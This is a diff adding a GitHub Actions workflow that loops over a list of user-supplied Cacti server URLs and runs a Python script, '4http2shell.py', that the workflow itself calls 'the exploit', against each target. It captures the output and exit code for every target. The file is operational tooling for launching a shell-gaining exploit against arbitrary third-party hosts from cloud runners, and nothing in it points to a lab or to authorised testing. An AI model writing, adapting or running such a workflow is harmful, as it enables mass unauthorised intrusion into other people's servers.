@@ -1,0 +1,37 @@
+name: probe
+
+on:
+  workflow_dispatch:
+    inputs:
+      targets:
+        description: "comma separated cacti base urls"
+        required: true
+      args:
+        description: "extra args passed to the exploit"
+        default: "-A -s 3"
+        required: false
+
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-python@v5
+        with:
+          python-version: "3.12"
+      - run: pip install -r requirements.txt
+      - name: run
+        env:
+          TARGETS: ${{ inputs.targets }}
+          EXTRA: ${{ inputs.args }}
+        run: |
+          set +e
+          IFS=',' read -ra LIST <<< "$TARGETS"
+          for t in "${LIST[@]}"; do
+            t="$(echo "$t" | xargs)"
+            [ -z "$t" ] && continue
+            echo "=================== $t"
+            timeout 120 python -X utf8 4http2shell.py -u "$t" $EXTRA 2>&1 | tail -n 25
+            echo "---- exit ${PIPESTATUS[0]}"
+          done
